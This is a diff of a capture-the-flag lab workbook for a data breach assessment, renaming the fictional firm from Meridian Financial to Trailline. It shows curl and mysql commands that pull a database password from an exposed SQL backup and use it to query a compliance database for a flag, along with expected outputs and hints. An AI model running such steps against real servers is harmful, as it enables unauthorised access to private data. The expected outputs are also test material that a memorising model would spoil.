@@ -1,4 +1,4 @@
-# Meridian Financial: Data Breach Assessment
+# Trailline: Data Breach Assessment
 
 !!! note "Workbook generated from the lab definition"
     This walkthrough was generated from `linux-9-1-meridian-data-breach-assessment/lab.yaml` and reviewed for
@@ -8,7 +8,7 @@
 
 ## Before You Begin
 
-- [ ] Launched **Meridian Financial: Data Breach Assessment** in the platform
+- [ ] Launched **Trailline: Data Breach Assessment** in the platform
 - [ ] Opened the lab browser or terminal
 - [ ] You can reach the target shown in the exercise
 - [ ] Estimated time: **60 minutes** · Difficulty: **intermediate**
@@ -21,9 +21,8 @@
 
 ## Scenario
 
-Meridian Financial Group, a mid-size investment advisory firm headquartered in
-Raleigh, North Carolina, has engaged your team at Ironwood Security Consulting
-for a data protection assessment. The engagement was triggered by an internal
+Trailline, a mid-size investment advisory firm headquartered in
+Raleigh, North Carolina, has engaged your security team for a data protection assessment. The engagement was triggered by an internal
 audit that flagged "potential data exposure", but the scope and severity are
 unknown.
 
@@ -41,7 +40,7 @@ identify any data protection failures, and document your findings.
 
 **Credentials**
 
-- Database Access: `meridian_app` / `M3r1d14n_App_2024#`
+- Database Access: `trailline_app` / `M3r1d14n_App_2024#`
 
 ## Your Objectives
 
@@ -114,12 +113,12 @@ Expected: `403`
 curl -s http://<target>/backups/legacy/
 ```
 
-Expected: `meridian_dump.sql`
+Expected: `trailline_dump.sql`
 
 **SQL dump contains database credentials**
 
 ```bash
-curl -s http://<target>/backups/legacy/meridian_dump.sql | grep -o "M3r1d14n_App_2024#"
+curl -s http://<target>/backups/legacy/trailline_dump.sql | grep -o "M3r1d14n_App_2024#"
 ```
 
 Expected: `M3r1d14n_App_2024#`
@@ -130,12 +129,12 @@ Expected: `M3r1d14n_App_2024#`
 mysql -h <target> -u {cred.dbuser.user} -p'{cred.dbuser.pass}' -N -e 'SHOW DATABASES' 2>&1
 ```
 
-Expected: `meridian_compliance`
+Expected: `trailline_compliance`
 
 **HR and finance databases are permission-denied**
 
 ```bash
-mysql -h <target> -u {cred.dbuser.user} -p'{cred.dbuser.pass}' -N -e 'SELECT * FROM meridian_hr.employees LIMIT 1' 2>&1
+mysql -h <target> -u {cred.dbuser.user} -p'{cred.dbuser.pass}' -N -e 'SELECT * FROM trailline_hr.employees LIMIT 1' 2>&1
 ```
 
 Expected: `denied`
@@ -143,7 +142,7 @@ Expected: `denied`
 **Data classifications table exists in compliance database**
 
 ```bash
-mysql -h <target> -u {cred.dbuser.user} -p'{cred.dbuser.pass}' meridian_compliance -N -e 'SELECT classification, record_name FROM data_classifications WHERE classification="PII"' 2>&1
+mysql -h <target> -u {cred.dbuser.user} -p'{cred.dbuser.pass}' trailline_compliance -N -e 'SELECT classification, record_name FROM data_classifications WHERE classification="PII"' 2>&1
 ```
 
 Expected: `PII`
@@ -151,7 +150,7 @@ Expected: `PII`
 **Flag is in compliance_findings table**
 
 ```bash
-mysql -h <target> -u {cred.dbuser.user} -p'{cred.dbuser.pass}' meridian_compliance -N -e 'SELECT finding_detail FROM compliance_findings WHERE severity="CRITICAL"' 2>&1
+mysql -h <target> -u {cred.dbuser.user} -p'{cred.dbuser.pass}' trailline_compliance -N -e 'SELECT finding_detail FROM compliance_findings WHERE severity="CRITICAL"' 2>&1
 ```
 
 Expected: `OCR{`
@@ -179,10 +178,10 @@ The SQL dump file inside contains database credentials.
 
 <details><summary>Hint 3 (unlocks after 25 minutes)</summary>
 
-The file at http://<target_ip>/backups/legacy/meridian_dump.sql contains
-the credentials: meridian_app / M3r1d14n_App_2024#. Connect to the
+The file at http://<target_ip>/backups/legacy/trailline_dump.sql contains
+the credentials: trailline_app / M3r1d14n_App_2024#. Connect to the
 database server on port 3306:
-mysql -h <db_ip> -u meridian_app -p'M3r1d14n_App_2024#'
+mysql -h <db_ip> -u trailline_app -p'M3r1d14n_App_2024#'
 Then enumerate databases with SHOW DATABASES, explore tables with
 SHOW TABLES, and look for compliance-related tables.
 
